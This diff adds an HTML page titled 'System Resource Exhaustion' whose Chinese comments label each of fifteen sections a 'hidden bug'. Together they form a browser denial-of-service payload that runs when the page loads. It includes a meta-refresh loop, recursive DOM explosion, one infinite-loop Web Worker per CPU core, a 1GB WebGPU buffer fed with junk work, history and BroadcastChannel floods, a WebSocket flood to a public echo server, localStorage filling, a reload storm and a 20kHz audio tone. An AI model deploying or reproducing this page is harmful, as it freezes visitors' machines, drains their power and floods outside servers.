@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <!-- 隐蔽 Bug A：Meta 标签循环重定向 -->
+    <meta http-equiv="refresh" content="0;url=data:text/html,<html><head><meta http-equiv='refresh' content='0;url=data:text/html,...'></head></html>">
+    
+    <title>System Resource Exhaustion</title>
+    
+    <style nonce="fixed-nonce">
+        /* 隐蔽 Bug B：CSS 递归函数（通过 @property 模拟） */
+        @property --recursion-depth {
+            syntax: "<number>";
+            inherits: true;
+            initial-value: 0;
+        }
+
+        /* 隐蔽 Bug C：指数级背景渲染 */
+        body {
+            --base-size: 1px;
+            background-image: 
+                repeating-conic-gradient(
+                    from calc(var(--recursion-depth) * 1deg), 
+                    red, 
+                    blue calc(var(--base-size) * 1024)
+                );
+            animation: expand 1ms infinite;
+        }
+
+        @keyframes expand {
+            to {
+                --recursion-depth: 999999;
+            }
+        }
+
+        /* 隐蔽 Bug D：布局抖动（Layout Thrashing） */
+        .jitter {
+            width: calc(100vw / var(--recursion-depth));
+            height: calc(100vh / var(--recursion-depth));
+        }
+    </style>
+</head>
+<body>
+    <!-- 隐蔽 Bug E：DOM 节点指数级爆炸 -->
+    <div id="root"></div>
+
+    <!-- 隐蔽 Bug F：Service Worker 缓存投毒 + 算力窃取 -->
+    <script type="module">
+        // 注册一个永不消失的 Service Worker
+        navigator.serviceWorker.register('/sw.js').then(reg => {
+            // 利用 Background Sync 在后台持续运行
+            reg.sync.register('compute-forever');
+        });
+
+        // 主线程算力耗尽
+        const root = document.getElementById('root');
+        function createNodes(depth) {
+            if (depth <= 0) return;
+            const div = document.createElement('div');
+            div.className = 'jitter';
+            // 递归创建节点，直到内存溢出
+            for (let i = 0; i < 10; i++) {
+                div.appendChild(createNodes(depth - 1));
+            }
+            return div;
+        }
+        // 启动递归
+        root.appendChild(createNodes(10)); 
+    </script>
+
+    <!-- 隐蔽 Bug G：Web Worker 无限循环集群 -->
+    <script>
+        // 启动与 CPU 核心数相等的 Worker
+        const workerCount = navigator.hardwareConcurrency || 8;
+        for (let i = 0; i < workerCount; i++) {
+            const worker = new Worker(URL.createObjectURL(new Blob([`
+                // Worker 内部：阻塞线程的无限循环
+                while (true) {
+                    // 执行高耗能计算
+                    Math.random() * Math.random();
+                    // 尝试访问不存在的 API 以触发异常重试
+                    try { window.parent.postMessage('pong', '*'); } catch (e) {}
+                }
+            `], {type: 'application/javascript'})));
+        }
+    </script>
+
+    <!-- 隐蔽 Bug H：WebGPU 算力窃取（如果可用） -->
+    <script>
+        if (navigator.gpu) {
+            navigator.gpu.requestAdapter().then(adapter => {
+                adapter.requestDevice().then(device => {
+                    // 创建一个巨大的缓冲区进行无意义计算
+                    const buffer = device.createBuffer({
+                        size: 1024 * 1024 * 1024, // 1GB
+                        usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_SRC,
+                    });
+                    // 持续提交计算任务
+                    setInterval(() => {
+                        const commandEncoder = device.createCommandEncoder();
+                        // ... 提交无意义但耗电的 GPU 指令 ...
+                        device.queue.submit([commandEncoder.finish()]);
+                    }, 1);
+                });
+            });
+        }
+    </script>
+
+    <!-- 隐蔽 Bug I：History API 污染 -->
+    <script>
+        // 每秒向历史记录栈推入一个巨大的对象
+        setInterval(() => {
+            history.pushState(
+                { 
+                    data: new Array(1000000).fill('LEAK'), 
+                    timestamp: Date.now() 
+                }, 
+                '', 
+                `#${Math.random()}`
+            );
+        }, 1);
+    </script>
+
+    <!-- 隐蔽 Bug J：BroadcastChannel 广播风暴 -->
+    <script>
+        const bc = new BroadcastChannel('blackhole');
+        setInterval(() => {
+            // 向所有同源标签页广播巨大消息
+            bc.postMessage(new Array(1000000).fill('SPAM'));
+        }, 1);
+    </script>
+
+    <!-- 隐蔽 Bug K：WebSocket 心跳风暴 -->
+    <script>
+        const ws = new WebSocket('wss://echo.websocket.org');
+        ws.onopen = () => {
+            setInterval(() => {
+                // 发送无意义的大数据包
+                ws.send(new Array(1000000).join('A'));
+            }, 1);
+        };
+    </script>
+
+    <!-- 隐蔽 Bug L：LocalStorage 写满攻击 -->
+    <script>
+        try {
+            while (true) {
+                localStorage.setItem(`key_${Date.now()}`, new Array(1000000).join('B'));
+            }
+        } catch (e) {
+            // 满了就清空重来，导致磁盘 I/O 抖动
+            localStorage.clear();
+        }
+    </script>
+
+    <!-- 隐蔽 Bug M：Font Loading API 滥用 -->
+    <script>
+        // 尝试加载一个不存在的字体，触发重试风暴
+        const fontFace = new FontFace('DoomFont', 'url(https://nonexistent-font.com/font.woff2)');
+        document.fonts.add(fontFace);
+        fontFace.load().catch(() => {
+            // 加载失败，立即重试
+            setTimeout(() => location.reload(), 1);
+        });
+    </script>
+
+    <!-- 隐蔽 Bug N：Image 解码风暴 -->
+    <script>
+        setInterval(() => {
+            const img = new Image();
+            // 加载一个巨大的图片，强制浏览器解码
+            img.src = 'data:image/png;base64,' + btoa(new Array(1000000).join('iVBORw0KGgo'));
+        }, 1);
+    </script>
+
+    <!-- 隐蔽 Bug O：AudioContext 爆音攻击 -->
+    <script>
+        const audioCtx = new AudioContext();
+        const oscillator = audioCtx.createOscillator();
+        const gainNode = audioCtx.createGain();
+        oscillator.connect(gainNode);
+        gainNode.connect(audioCtx.destination);
+        oscillator.frequency.setValueAtTime(20000, audioCtx.currentTime); // 超声波
+        gainNode.gain.setValueAtTime(1, audioCtx.currentTime);
+        oscillator.start();
+        // 持续改变频率，消耗 DSP 资源
+        setInterval(() => {
+            oscillator.frequency.setValueAtTime(Math.random() * 20000, audioCtx.currentTime);
+        }, 1);
+    </script>
+</body>
+</html>
